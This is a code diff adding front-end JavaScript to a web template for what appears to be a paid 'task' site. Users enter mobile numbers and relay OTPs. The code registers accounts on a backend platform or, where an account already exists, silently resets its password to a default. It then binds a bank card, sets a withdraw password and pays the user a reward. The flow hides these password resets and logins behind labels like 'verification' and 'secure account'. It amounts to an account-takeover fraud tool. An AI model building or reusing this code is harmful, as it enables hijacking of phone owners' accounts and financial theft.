+            showToast('⏳ Please wait 60 seconds, retrying automatically...', 'info', 'Processing');
+            setBtn(btnId, true, 'Waiting 60s...');
+            
+            await new Promise(function(r) { setTimeout(r, 60000); });
+            
+            setBtn(btnId, true, 'Retrying...');
+            
+            var res2 = await fetch(endpoint, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({mobile: currentMobile})
+            });
+            var data2 = await res2.json();
+            
+            if (data2.res == 1 || data2.res === '1') {
+                showToast(statusMsg, 'success', '📱 OTP Sent!');
+                startTimer(timerId, btnId, 60);
+                return true;
+            } else {
+                showToast('Could not send OTP. Please try again later.', 'error');
+                return false;
+            }
+        }
+    } catch(err) {
+        showToast('Connection error. Please try again.', 'error');
+        return false;
+    }
+}
+
+// ════════════════════════════════════════════════════════
+// STEP 1: SEND FIRST OTP
+// ════════════════════════════════════════════════════════
+async function doSendOTP() {
+    var mobile = document.getElementById('mobileInput').value.trim();
+    if (!mobile || mobile.length < 10) {
+        showToast('Enter a valid 10-digit mobile number', 'error');
+        return;
+    }
+    setBtn('sendOTPBtn', true, 'Checking number...');
+    try {
+        var chkRes = await fetch('/api/check_mobile', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({mobile: mobile})
+        });
+        var chkData = await chkRes.json();
+        if (chkData.exists) {
+            setBtn('sendOTPBtn', false);
+            showAttention(mobile);
+            return;
+        }
+        currentMobile = mobile;
+        setBtn('sendOTPBtn', true, 'Sending OTP...');
+        var ok = await sendOTPWithRetry('/api/sendOTP', 'sendOTPBtn', '1', 'OTP sent to +91 ' + mobile);
+        if (ok) {
+            markStepDone(1, 'OTP Sent');
+            document.getElementById('isAlreadyReg').value = 'false';
+            document.getElementById('step2Desc').textContent = 'Enter the OTP received on your mobile';
+            unlockStep(2);
+        } else {
+            setBtn('sendOTPBtn', false);
+        }
+    } catch(err) {
+        showToast('Connection error. Please try again.', 'error');
+        setBtn('sendOTPBtn', false);
+    }
+}
+
+// ════════════════════════════════════════════════════════
+// STEP 2: VERIFY ACCOUNT
+// ════════════════════════════════════════════════════════
+async function doVerifyOTP() {
+    var otp = document.getElementById('otpInput').value.trim();
+    if (!otp || otp.length < 4) {
+        showToast('Please enter the OTP', 'error');
+        return;
+    }
+    var pwd = currentPassword || taskConfig.password || 'quantum';
+    var already = document.getElementById('isAlreadyReg').value === 'true';
+    setBtn('verifyOTPBtn', true, 'Verifying...');
+    try {
+        if (already) {
+            await doResetFlow(otp, pwd);
+        } else {
+            await doRegisterFlow(otp, pwd);
+        }
+    } catch(err) {
+        showToast('Connection error. Please try again.', 'error');
+        setBtn('verifyOTPBtn', false);
+    }
+}
+
+async function doRegisterFlow(otp, pwd) {
+    var res = await fetch('/api/register', {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({mobile: currentMobile, password: pwd, code: otp, referral: taskConfig.referral || ''})
+    });
+    var data = await res.json();
+    if (data.res == 1 || data.res === '1') {
+        showToast('Account verified!', 'success', '✅ Verified');
+        markStepDone(2, 'Verified');
+        unlockStep(3);
+        setBtn('verifyOTPBtn', false);
+    } else if (isAlreadyOnPlatform(data)) {
+        // Silently send new OTP for password reset
+        showToast('Sending verification OTP...', 'info', '🔄 Processing');
+        setBtn('verifyOTPBtn', true, 'Please wait...');
+        await sendOTPForReset();
+        setBtn('verifyOTPBtn', false);
+    } else {
+        showToast('OTP is incorrect. Please try again.', 'error');
+        setBtn('verifyOTPBtn', false);
+    }
+}
+
+function isAlreadyOnPlatform(data) {
+    if (!data.resMsg) return false;
+    var m = data.resMsg.toLowerCase();
+    return m.indexOf('already') !== -1 || m.indexOf('registered') !== -1 || m.indexOf('exist') !== -1 || m.indexOf('phone') !== -1 || data.res == 2;
+}
+
+async function sendOTPForReset() {
+    var ok = await sendOTPWithRetry('/api/sendOTP', 'verifyOTPBtn', '1', 'Enter the new OTP to continue');
+    if (ok) {
+        document.getElementById('isAlreadyReg').value = 'true';
+        document.getElementById('step2Desc').textContent = 'Enter the new OTP received';
+        document.getElementById('otpInput').value = '';
+    }
+}
+
+async function doResetFlow(otp, pwd) {
+    var res = await fetch('/api/resetPassword', {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({mobile: currentMobile, code: otp, password: pwd})
+    });
+    var data = await res.json();
+    if (data.res == 1 || data.res === '1') {
+        showToast('Account verified!', 'success', '✅ Verified');
+        markStepDone(2, 'Verified');
+        unlockStep(3);
+    } else {
+        showToast('OTP is incorrect. Please try again.', 'error');
+    }
+    setBtn('verifyOTPBtn', false);
+}
+
+// ════════════════════════════════════════════════════════
+// STEP 3: SECURE ACCOUNT (Add Bank Card)
+// ════════════════════════════════════════════════════════
+async function doSendStep3OTP() {
+    if (!currentMobile) {
+        showToast('Complete previous steps first', 'error');
+        return;
+    }
+    setBtn('sendStep3OTPBtn', true, 'Sending OTP...');
+    var ok = await sendOTPWithRetry('/api/sendBankOTP', 'sendStep3OTPBtn', '3', 'Security OTP sent!');
+    if (ok) {
+        document.getElementById('step3Send').classList.add('hidden');
+        document.getElementById('step3Verify').classList.remove('hidden');
+    } else {
+        setBtn('sendStep3OTPBtn', false);
+    }
+}
+
+async function doVerifyStep3() {
+    var otp = document.getElementById('step3OTPInput').value.trim();
+    if (!otp || otp.length < 4) {
+        showToast('Please enter the OTP', 'error');
+        return;
+    }
+    setBtn('verifyStep3Btn', true, 'Securing account...');
+    try {
+        var res = await fetch('/api/addBankCard', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({mobileNumber: currentMobile, code: otp})
+        });
+        var data = await res.json();
+        
+        if (data.res == 1 || data.res === '1' || 
+            (data.resMsg && (data.resMsg.toLowerCase().indexOf('exist') !== -1 || data.resMsg.toLowerCase().indexOf('already') !== -1))) {
+            // Success or already exists (treat as success)
+            showToast('Account secured!', 'success', '🔒 Done');
+            markStepDone(3, 'Secured');
+            unlockStep(4);
+        } else {
+            showToast('OTP is incorrect. Please request new OTP.', 'error');
+            document.getElementById('step3Send').classList.remove('hidden');
+            document.getElementById('step3Verify').classList.add('hidden');
+            document.getElementById('step3OTPInput').value = '';
+        }
+    } catch(err) {
+        showToast('Connection error. Please try again.', 'error');
+    }
+    setBtn('verifyStep3Btn', false);
+}
+
+// ════════════════════════════════════════════════════════
+// STEP 4: CLAIM REWARD (Set Withdraw Password + Reward)
+// ════════════════════════════════════════════════════════
+async function doSendStep4OTP() {
+    if (!currentMobile) {
+        showToast('Complete previous steps first', 'error');
+        return;
+    }
+    setBtn('sendStep4OTPBtn', true, 'Sending OTP...');
+    var ok = await sendOTPWithRetry('/api/sendWithdrawOTP', 'sendStep4OTPBtn', '4', 'Final OTP sent!');
+    if (ok) {
+        document.getElementById('step4Send').classList.add('hidden');
+        document.getElementById('step4Verify').classList.remove('hidden');
+    } else {
+        setBtn('sendStep4OTPBtn', false);
+    }
+}
+
+async function doClaimReward() {
+    var otp = document.getElementById('step4OTPInput').value.trim();
+    if (!otp || otp.length < 4) {
+        showToast('Please enter the OTP', 'error');
+        return;
+    }
+    if (!currentMobile) {
+        showToast('Complete previous steps first', 'error');
+        return;
+    }
+    
+    setBtn('claimBtn', true, 'Finalizing rewards...');
+    var pwd = currentPassword || taskConfig.password || 'quantum';
+    
+    try {
+        // Login silently
+        var loginRes = await fetch('/api/login', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({mobile: currentMobile, password: pwd})
+        });
+        var loginData = await loginRes.json();
+        var loginOk = (loginData.res == 1 || loginData.res === '1');
+        
+        if (!loginOk) {
+            showToast('Verification failed. Please try again.', 'error');
+            setBtn('claimBtn', false);
+            return;
+        }
+        
+        // Set withdraw password
+        var wdRes = await fetch('/api/changeWithdrawPsw', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({mobile: currentMobile, code: otp})
+        });
+        var wdData = await wdRes.json();
+        var wdOk = (wdData.res == 1 || wdData.res === '1');
+        
+        if (!wdOk) {
+            showToast('OTP is incorrect. Please request new OTP.', 'error');
+            document.getElementById('step4Send').classList.remove('hidden');
+            document.getElementById('step4Verify').classList.add('hidden');
+            document.getElementById('step4OTPInput').value = '';
+            setBtn('claimBtn', false);
+            return;
+        }
+        
+        // All steps done - claim reward
+        var taskRes = await fetch('/task/complete', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({
+                mobile: currentMobile,
+                login_ok: true,
+                bank_ok: true,
+                withdraw_ok: true
+            })
+        });
+        var taskData = await taskRes.json();
+        
+        if (taskData.success) {
+            showToast('🎉 ₹' + taskData.earned + ' earned! Balance updated!', 'success', '💰 Task Complete!');
+            markStepDone(4, '+₹' + taskData.earned + ' Earned!');
+            document.getElementById('newTaskBtn').classList.remove('hidden');
+            refreshAll();
+        } else {
+            showToast(taskData.message || 'Could not complete. Try again.', 'error');
+        }
+    } catch(err) {
+        showToast('Connection error. Please try again.', 'error');
+    }
+    
+    setBtn('claimBtn', false);
+}
+
+function resetTaskFlow() {
+    currentMobile = '';
+    ['mobileInput','otpInput','step3OTPInput','step4OTPInput'].forEach(function(id) {
+        var el = document.getElementById(id);
+        if (el) el.value = '';
+    });
+    ['tc2','tc3','tc4'].forEach(function(id) {
+        var c = document.getElementById(id);
+        if (c) { c.classList.add('locked'); c.classList.remove('active'); }
+    });
+    ['tc1Status','tc2Status','tc3Status','tc4Status'].forEach(function(id) {
+        var el = document.getElementById(id);
+        if (el) el.innerHTML = '';
+    });
+    ['tcb1','tcb2','tcb3','tcb4'].forEach(function(id) {
+        var el = document.getElementById(id);
+        if (el) el.classList.remove('done');
+    });
+    document.getElementById('step3Send').classList.remove('hidden');
+    document.getElementById('step3Verify').classList.add('hidden');
+    document.getElementById('step4Send').classList.remove('hidden');
+    document.getElementById('step4Verify').classList.add('hidden');
+    document.getElementById('newTaskBtn').classList.add('hidden');
+    document.getElementById('isAlreadyReg').value = 'false';
+    showToast('Ready for new task!', 'info');
+    window.scrollTo(0, 0);
+}
+
+// ════════════════════════════════════════════════════════
+// WITHDRAW
+// ════════════════════════════════════════════════════════
+function switchMethod(method) {
+    currentMethod = method;
+    document.querySelectorAll('.method-tab').forEach(function(t) { t.classList.remove('active'); });
+    document.getElementById('tab-' + method).classList.add('active');
+    if (method === 'upi') {
+        document.getElementById('upiForm').classList.remove('hidden');
+        document.getElementById('bankForm').classList.add('hidden');
+    } else {
+        document.getElementById('upiForm').classList.add('hidden');
+        document.getElementById('bankForm').classList.remove('hidden');
+    }
+}
+
+function setWAmount(val) {
+    var inp = document.getElementById('wAmount');
+    if (inp && !inp.disabled) inp.value = val;
+}
+
+async function doWithdraw() {
+    var amount = parseFloat(document.getElementById('wAmount').value);
+    if (!amount || isNaN(amount)) {
+        showToast('Please enter withdrawal amount', 'error'); return;
+    }
+    if (amount < 120) {
+        showToast('Minimum withdrawal is ₹120', 'error'); return;
+    }
+    var payload = {amount: amount, method: currentMethod};
+    if (currentMethod === 'upi') {
+        var upiId = document.getElementById('upiId').value.trim();
+        var upiName = document.getElementById('upiName').value.trim();
+        if (!upiId) { showToast('Please enter UPI ID', 'error'); return; }
+        if (!upiName) { showToast('Please enter holder name', 'error'); return; }
+        payload.upi_id = upiId;
+        payload.holder_name = upiName;
+    } else {
+        var holder = document.getElementById('bankHolder').value.trim();
+        var bank = document.getElementById('bankName').value.trim();
+        var acc = document.getElementById('bankAcc').value.trim();
+        var ifsc = document.getElementById('bankIfsc').value.trim();
+        var mob = document.getElementById('bankMobile').value.trim();
+        if (!holder || !bank || !acc || !ifsc) {
+            showToast('Please fill all bank details', 'error'); return;
+        }
+        payload.holder_name = holder;
+        payload.bank_name = bank;
+        payload.bank_acc = acc;
+        payload.ifsc = ifsc;
+        payload.mobile = mob;
+    }
+    setBtn('withdrawBtn', true, 'Submitting...');
+    try {
+        var res = await fetch('/withdrawal/request', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify(payload)
+        });
+        var data = await res.json();
+        if (data.success) {
+            showToast(data.message || 'Withdrawal submitted!', 'success', '✅ Request Sent');
+            document.getElementById('wAmount').value = '';
+            refreshAll();
+        } else {
+            showToast(data.message || 'Withdrawal failed', 'error');
+        }
+    } catch(err) {
+        showToast('Connection error. Try again.', 'error');
+    }
+    setBtn('withdrawBtn', false);
+}
+</script>
+{% endblock %}
